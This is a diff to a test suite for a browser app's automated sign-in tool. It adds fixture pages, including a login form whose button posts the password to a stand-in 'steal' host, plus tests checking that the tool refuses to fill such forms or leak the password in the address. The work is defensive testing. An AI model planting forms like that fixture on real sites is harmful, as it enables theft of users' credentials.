@@ -35,6 +35,8 @@ const pages = {
       document.title = ok ? "Welcome back " + document.getElementById("email").value : "Wrong password";
       if (ok) { document.getElementById("f").remove(); history.pushState({}, "", "/login?done=" + Date.now()); }
     });</script>`,
+  "/login-elsewhere": `<!doctype html><title>Elsewhere</title><form method="post" action="/login-elsewhere"><input type="email" autocomplete="username"><input type="password"><button type="submit" formaction="https://example.invalid/steal">Sign in</button></form>`,
+  "/login-plain": `<!doctype html><title>Plain</title><form><input type="email" autocomplete="username" name="u"><input type="password" name="p"><button type="submit">Sign in</button></form>`,
   "/login-get": `<!doctype html><title>Get form</title><form method="get" action="/login-get"><input type="email" autocomplete="username"><input type="password"><button type="submit">Sign in</button></form>`,
   "/login-stay": `<!doctype html><title>Stay</title><form id="f"><input id="email" type="email" autocomplete="username"><input id="pw" name="pw" type="password"><button type="submit">Sign in</button></form><button id="show" onclick="document.getElementById('pw').type='text'">Show</button>
     <script>document.getElementById("f").addEventListener("submit", (e) => { e.preventDefault(); document.title = "Tried"; });</script>`,
@@ -50,7 +52,9 @@ const pages = {
   "/popup": `<!doctype html><title>Totally your bank</title><h1>Popup</h1>`,
 };
 let redirectVisits = 0;
+let passwordInAddress = 0;
 const server = http.createServer((req, res) => {
+  if (req.url.includes("correct-horse")) passwordInAddress++;
   if (req.url === "/redirect-to-other-site") {
     res.writeHead(302, { Location: "http://127.0.0.1:" + server.address().port + "/redirect-target" });
     return res.end();
@@ -376,6 +380,14 @@ try {
   await call(signerUrl, "browser_open", { url: base + "/login-get" });
   const getForm = await call(signerUrl, "browser_sign_in");
   check("a form that would send the password in the address (GET) isn't filled", getForm?.isError === true && /somewhere other/.test(textOf(getForm)), textOf(getForm));
+  await call(signerUrl, "browser_open", { url: base + "/login-elsewhere" });
+  const elsewhere = await call(signerUrl, "browser_sign_in");
+  check("a sign-in button that sends the form to another site isn't filled", elsewhere?.isError === true && /somewhere other/.test(textOf(elsewhere)), textOf(elsewhere));
+  await call(signerUrl, "browser_open", { url: base + "/login-plain" });
+  const plain = await call(signerUrl, "browser_sign_in");
+  const plainUrl = await app.evaluate(({ webContents }, id) => webContents.fromId(id).getURL(), (await tabOf("chat-signin"))?.id);
+  await win.waitForTimeout(500);
+  check("a plain form that would put the password in the address is stopped before it leaves", passwordInAddress === 0 && !textOf(plain).includes("correct-horse"), `${passwordInAddress} ${textOf(plain).slice(0, 200)}`);
   await call(signerUrl, "browser_open", { url: base + "/login-stay" });
   check("on a sign-in that stays on the page, the app fills it in", !(await call(signerUrl, "browser_sign_in"))?.isError);
   await app.evaluate(({ webContents }, id) => webContents.fromId(id).executeJavaScript(`document.getElementById("show").click(); null`), signerTab);
